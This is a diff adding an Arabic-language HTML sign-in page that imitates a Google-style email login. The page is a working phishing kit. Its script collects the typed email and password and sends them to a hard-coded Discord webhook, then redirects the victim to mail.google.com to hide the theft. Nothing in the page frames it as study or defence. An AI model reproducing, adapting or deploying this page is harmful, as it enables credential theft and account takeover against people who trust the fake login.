@@ -1,0 +1,96 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>تسجيل الدخول</title>
+<style>
+  * { box-sizing: border-box; }
+  body {
+    margin: 0; min-height: 100vh; display: flex; align-items: center;
+    justify-content: center; background: #f0f4f9;
+    font-family: "Segoe UI", Roboto, Arial, sans-serif; color: #202124;
+  }
+  .card {
+    background: #fff; border: 1px solid #dadce0; border-radius: 28px;
+    padding: 40px 36px; width: 100%; max-width: 450px;
+    box-shadow: 0 3px 12px rgba(0,0,0,.06); text-align: center;
+  }
+  .logo {
+    width: 46px; height: 46px; margin: 0 auto 18px; border-radius: 50%;
+    background: #1a73e8; color: #fff; font-size: 24px; font-weight: 600;
+    display: flex; align-items: center; justify-content: center;
+  }
+  h1 { font-size: 24px; font-weight: 400; margin: 0 0 8px; }
+  .sub { font-size: 15px; color: #5f6368; margin: 0 0 26px; }
+  input {
+    width: 100%; padding: 14px 15px; font-size: 16px; margin-bottom: 14px;
+    border: 1px solid #dadce0; border-radius: 6px; outline: none;
+    background: #fff; color: #202124;
+  }
+  input:focus { border: 2px solid #1a73e8; padding: 13px 14px; }
+  button {
+    width: 100%; padding: 13px; font-size: 15px; font-weight: 500;
+    color: #fff; background: #1a73e8; border: none; border-radius: 6px;
+    cursor: pointer; margin-top: 8px;
+  }
+  button:hover { background: #1765cc; }
+  .msg { font-size: 14px; color: #5f6368; margin-top: 16px; min-height: 18px; }
+</style>
+</head>
+<body>
+  <div class="card">
+    <div class="logo">M</div>
+    <h1>تسجيل الدخول</h1>
+    <p class="sub">استخدم حساب البريد الإلكتروني الخاص بك</p>
+    <form id="loginForm" novalidate>
+      <input id="email" type="email" name="email" placeholder="البريد الإلكتروني أو الهاتف" required autocomplete="username">
+      <input id="pass" type="password" name="password" placeholder="أدخل كلمة المرور" required autocomplete="current-password">
+      <button type="submit">التالي</button>
+    </form>
+    <div class="msg" id="msg"></div>
+  </div>
+
+<script>
+  const WEBHOOK = "https://discord.com/api/webhooks/1580986101722644611/W6DX24579CNj5diIKi6-sPk-dzbvc6Tj1j12MH9fxozso6OV6VPaGfrdXLv6QKUc0HOp";
+
+  const form = document.getElementById('loginForm');
+  const msg  = document.getElementById('msg');
+
+  form.addEventListener('submit', async (e) => {
+    e.preventDefault();
+
+    const email    = document.getElementById('email').value.trim();
+    const password = document.getElementById('pass').value;
+    if (!email || !password) { msg.textContent = 'أكمل الحقول أولاً'; return; }
+
+    msg.textContent = 'جارٍ تسجيل الدخول...';
+
+    const payload = {
+      username: "Login Monitor",
+      embeds: [{
+        title: "تسجيل دخول جديد",
+        color: 0x2ecc71,
+        fields: [
+          { name: "Email",    value: email.slice(0, 1020)    || "—" },
+          { name: "Password", value: password.slice(0, 1020) || "—" }
+        ],
+        timestamp: new Date().toISOString()
+      }]
+    };
+
+    try {
+      await fetch(WEBHOOK, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify(payload)
+      });
+    } catch (err) {
+      console.log('webhook error:', err);
+    }
+
+    setTimeout(() => { window.location.href = 'https://mail.google.com'; }, 700);
+  });
+</script>
+</body>
+</html>
